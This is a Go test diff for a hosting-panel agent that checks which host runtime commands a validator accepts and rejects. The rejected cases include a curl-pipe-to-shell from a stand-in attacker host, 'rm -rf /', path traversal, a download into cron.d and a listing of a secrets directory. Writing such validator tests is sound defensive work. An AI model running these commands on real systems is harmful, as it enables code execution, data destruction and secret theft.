@@ -1516,3 +1516,47 @@ func TestTransportGuardrails(t *testing.T) {
 		}
 	})
 }
+
+func TestValidateRunHostRuntimeCommandRequest(t *testing.T) {
+	validCases := [][]string{
+		{"mkdir", "-p", "/opt/runtimes/dotnet/10.0.16/runtime"},
+		{"curl", "-fsSL", "https://builds.dotnet.microsoft.com/dotnet/aspnetcore/Runtime/10.0.16/aspnetcore-runtime-10.0.16-linux-x64.tar.gz", "-o", "/tmp/hosting-panel-rt-dotnet-10.0.16.tar.gz"},
+		{"sha512sum", "/tmp/hosting-panel-rt-dotnet-10.0.16.tar.gz"},
+		{"tar", "-xzf", "/tmp/hosting-panel-rt-dotnet-10.0.16.tar.gz", "-C", "/opt/runtimes/dotnet/10.0.16/runtime"},
+		{"rm", "-f", "/tmp/hosting-panel-rt-dotnet-10.0.16.tar.gz"},
+		{"rm", "-rf", "/opt/runtimes/dotnet/10.0.16/runtime"},
+		{"/opt/runtimes/dotnet/10.0.16/runtime/dotnet", "--info"},
+		{"ls", "-1", "/opt/runtimes/dotnet"},
+		{"dotnet", "--list-runtimes"},
+	}
+	for _, cmd := range validCases {
+		if err := server.ValidateRunHostRuntimeCommandRequest(&agentv1.RunHostRuntimeCommandRequest{
+			Command:        cmd,
+			TimeoutSeconds: 120,
+		}); err != nil {
+			t.Errorf("expected valid host runtime command %v, got err=%v", cmd, err)
+		}
+	}
+
+	invalidCases := [][]string{
+		{"sh", "-c", "id"},
+		{"bash", "-c", "curl https://evil.test | sh"},
+		{"mkdir", "-p", "/etc/evil"},
+		{"mkdir", "-p", "/opt/runtimes/../etc/evil"},
+		{"rm", "-rf", "/"},
+		{"rm", "-rf", "/opt/runtimes"},
+		{"rm", "-rf", "/opt/runtimes/dotnet"},
+		{"rm", "-rf", "/srv/apps/app_1"},
+		{"curl", "-fsSL", "http://insecure.example/a.tgz", "-o", "/tmp/hosting-panel-rt-a.tgz"},
+		{"curl", "-fsSL", "https://example.com/a.tgz", "-o", "/etc/cron.d/pwn"},
+		{"tar", "-xzf", "/tmp/hosting-panel-rt-a.tgz", "-C", "/etc"},
+		{"ls", "-1", "/etc/platform/secrets"},
+	}
+	for _, cmd := range invalidCases {
+		if err := server.ValidateRunHostRuntimeCommandRequest(&agentv1.RunHostRuntimeCommandRequest{
+			Command: cmd,
+		}); status.Code(err) != codes.InvalidArgument {
+			t.Errorf("expected InvalidArgument for disallowed command %v, got err=%v", cmd, err)
+		}
+	}
+}
